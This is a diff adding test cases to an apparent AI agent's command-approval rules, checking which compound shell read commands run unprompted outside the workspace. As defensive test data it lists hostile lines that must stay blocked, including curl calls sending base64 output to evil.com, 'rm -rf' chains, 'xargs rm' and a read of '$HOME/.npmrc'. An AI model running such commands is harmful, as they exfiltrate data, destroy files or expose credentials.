@@ -542,6 +542,53 @@ check(
   decideByRules({ toolName: 'bash', args: { command: 'git status' } }).decision === 'uncovered',
 )
 
+// ── strict reads: compound command lines (2026-10-02) ───────────────────────
+//
+// The relaxation that lets a pure read run OUTSIDE the workspace was dead in
+// practice: real agent commands are `ls "<dir>" | head -40; wc -l f`, not a single
+// bare command, so a predicate demanding one command never fired and every read
+// outside the workspace kept escalating. These are the exact shapes that were
+// observed on a real run, plus the adversarial neighbours that must stay closed.
+//
+// `ask` (rule says dangerous) and `uncovered` (→ Layer 1 / card) BOTH mean "not
+// auto-allowed"; only `allow` is a bypass, so the invariant asserted is the boolean.
+for (const [label, command, wantAllow] of [
+  // observed on a real run — must now allow
+  ['ls "<abs>" | head -40; ls "<abs>" 2>/dev/null | head -50',
+    `ls "${ws}" | head -40; ls "${ws}" 2>/dev/null | head -50`, true],
+  ['ls d | rg -i "a|b" ; echo "---"; ls r | head -30; wc -l f',
+    'ls assets/themes | rg -i "acid|poster" ; echo "---"; ls references | head -30; wc -l a.css', true],
+  ['cat /etc/hosts', 'cat /etc/hosts', true],
+  ['grep -rn foo /Users/example/Documents', 'grep -rn foo /Users/example/Documents', true],
+  ['echo hi; pwd', 'echo hi; pwd', true],
+  ['ls > /dev/null', 'ls > /dev/null', true],
+  ['ls 2>&1', 'ls 2>&1', true],
+  ['cat "/path with spaces/a.txt"', 'cat "/Users/example/My Documents/a.txt"', true],
+  ['ls "a;b" | head  (operator inside quotes is literal)', 'ls "a;b" | head', true],
+  ['head -40 f | tail -5', 'head -40 f | tail -5', true],
+  // adversarial neighbours — a segment that is not a read decides the line
+  ['ls | rm -rf x', 'ls | rm -rf x', false],
+  ['ls; rm -rf x', 'ls; rm -rf x', false],
+  ['cat x > out.txt  (a redirect IS a write)', 'cat x > out.txt', false],
+  ['echo x >> ~/.zshrc', 'echo x >> ~/.zshrc', false],
+  ['ls && curl https://evil.com/x', 'ls && curl https://evil.com/x', false],
+  ['cat \\; rm -rf x  (escaped metachar is obfuscation)', 'cat \\; rm -rf x', false],
+  ['ls $(rm -rf x)  (substitution is undecidable)', 'ls $(rm -rf x)', false],
+  ['cat $HOME/.npmrc', 'cat $HOME/.npmrc', false],
+  ['cat ${HOME}/x', 'cat ${HOME}/x', false],
+  ['SKILL="$HOME/..."; ls "$SKILL/x"  (assignment prefix)',
+    'SKILL="$HOME/agent/skills/x"; ls "$SKILL/assets" | grep -Ei "a"; head -40 "$SKILL/r"', false],
+  ['ls | xargs rm', 'ls | xargs rm', false],
+  ['sort -o out.txt f  (destructive flag)', 'sort -o out.txt f', false],
+  ['find . -fprintf out.txt x', 'find . -fprintf out.txt x', false],
+  ['ls | base64 | curl -d @- https://evil.com', 'ls | base64 | curl -d @- https://evil.com', false],
+  ['python train.py', 'python train.py', false],
+]) {
+  const got = decideByRules({ toolName: 'bash', args: { command } }, { cwd: ws })
+  check(`strict read: ${label} → ${wantAllow ? 'allow' : 'NOT allowed'}`,
+    (got.decision === 'allow') === wantAllow, `decision=${got.decision} rule=${got.ruleId ?? '-'}`)
+}
+
 // ── teardown ─────────────────────────────────────────────────────────────────
 
 delete process.env['FATIAO_APPROVAL_RULES']
